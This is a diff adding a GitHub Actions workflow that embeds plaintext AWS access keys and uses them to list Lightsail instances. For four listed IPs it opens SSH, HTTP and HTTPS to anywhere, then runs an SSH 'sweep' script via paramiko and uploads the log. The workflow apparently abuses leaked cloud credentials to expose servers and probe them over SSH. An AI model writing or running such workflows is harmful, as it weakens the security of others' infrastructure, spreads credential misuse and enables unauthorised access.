@@ -1,0 +1,37 @@
+name: kilo15951
+on:
+  workflow_dispatch:
+jobs:
+  sweep:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - uses: actions/checkout@v4
+      - name: aws-identity-and-open-ports
+        env:
+          AWS_ACCESS_KEY_ID: AKIAUXJY4WFL7UBCCMPO
+          AWS_SECRET_ACCESS_KEY: 6cNBEsaK+o5ZL5YYekwxATRvqNGH/OLJi3Qvl2/
+          AWS_DEFAULT_REGION: ap-southeast-1
+          AWS_EC2_METADATA_DISABLED: "true"
+        run: |
+          set +e
+          echo "== caller identity"; aws sts get-caller-identity
+          echo "== instances"; aws lightsail get-instances --region ap-southeast-1 --query 'instances[].{name:name,ip:publicIpAddress,ports:ports[].{f:fromPort,t:toPort,p:protocol,a:accessFrom}}' --output json | head -200
+          MAP=$(aws lightsail get-instances --region ap-southeast-1 --query 'instances[].[publicIpAddress,name]' --output text)
+          echo "$MAP" > instmap.txt; cat instmap.txt
+          for ip in 122.248.195.58 52.148.83.220 18.142.232.224 18.138.25.45; do
+            n=$(grep -w "^$ip" instmap.txt | awk '{print $2}')
+            echo "-- opening 22 on $ip ($n)"
+            [ -z "$n" ] && continue
+            aws lightsail put-instance-public-ports --region ap-southeast-1 --instance-name "$n" --ports '[{"fromPort":22,"toPort":22,"protocol":"tcp","accessFrom":"anywhere"},{"fromPort":80,"toPort":80,"protocol":"tcp","accessFrom":"anywhere"},{"fromPort":443,"toPort":443,"protocol":"tcp","accessFrom":"anywhere"}]'
+          done
+      - name: ssh-sweep
+        timeout-minutes: 25
+        run: |
+          (python3 -m pip install --quiet paramiko || pip install --quiet paramiko) 2>&1 | tail -2
+          python3 k15951_sweep.py 2>&1 | tee sweep.log
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: sweep
+          path: sweep.log
